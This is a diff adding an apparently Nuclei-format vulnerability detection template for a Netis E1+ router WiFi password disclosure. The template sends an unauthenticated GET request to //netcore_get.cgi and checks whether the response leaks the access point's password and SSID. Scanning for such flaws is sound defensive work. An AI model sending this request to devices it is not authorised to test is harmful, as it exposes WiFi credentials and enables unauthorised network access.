@@ -1,0 +1,29 @@
+id: netis-info-leak
+info:
+  name: Netis E1+ V1.2.32533 - WiFi Password Disclosure
+  severity: high
+  tags:
+  - netis
+  - exposure
+  - edb
+  - vuln
+requests:
+- raw:
+  - 'GET //netcore_get.cgi HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Cookie: homeFirstShow=yes
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: body
+    condition: and
+    words:
+    - rp_ap_password
+    - rp_ap_ssid
